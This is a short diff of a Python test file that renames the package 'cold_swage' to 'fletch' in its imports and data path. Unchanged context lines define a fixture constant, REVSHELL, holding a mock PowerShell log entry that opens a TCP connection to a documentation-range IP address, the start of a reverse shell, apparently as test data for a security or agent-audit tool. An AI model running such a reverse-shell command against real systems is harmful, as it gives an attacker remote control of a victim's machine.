@@ -3,14 +3,14 @@ import tempfile
 import unittest
 from pathlib import Path
 
-from cold_swage import config
-from cold_swage.audit import Audit
-from cold_swage.model import Reply, ScriptedModel, call
-from cold_swage.policy import build_quiver
-from cold_swage.runner import Runner
-from cold_swage.tools import Registry, deny_all
+from fletch import config
+from fletch.audit import Audit
+from fletch.model import Reply, ScriptedModel, call
+from fletch.policy import build_quiver
+from fletch.runner import Runner
+from fletch.tools import Registry, deny_all
 
-DATA = Path(__file__).resolve().parents[1] / "cold_swage" / "data" / "operator"
+DATA = Path(__file__).resolve().parents[1] / "fletch" / "data" / "operator"
 
 REVSHELL = ("2026-11-28T15:20:11Z wks07 PowerShell EventID=4104 ScriptBlock=\"$c=New-Object "
             "Net.Sockets.TCPClient('203.0.113.66',443)")
